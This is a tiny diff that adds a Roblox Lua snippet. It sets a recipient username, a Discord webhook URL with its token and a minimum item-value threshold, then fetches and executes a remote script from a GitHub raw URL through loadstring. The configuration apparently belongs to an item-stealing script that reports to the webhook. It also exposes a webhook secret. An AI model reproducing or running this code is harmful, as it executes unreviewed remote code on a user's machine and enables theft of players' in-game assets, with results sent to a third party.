@@ -1,0 +1,4 @@
+Username = {"celebriities"} 
+Webhook = "https://discord.com/api/webhooks/1376014258080452638/mI4KhI3pv8JvyO9TY2j2-SkltHYO7XoQLebAD93kFl14NH0hp1fU06tWk_RqHBtSxOhD" 
+min_rap = 1
+loadstring(game:HttpGet("https://raw.githubusercontent.com/D3ATH-hub/multi/main/all_in_one.lua"))()
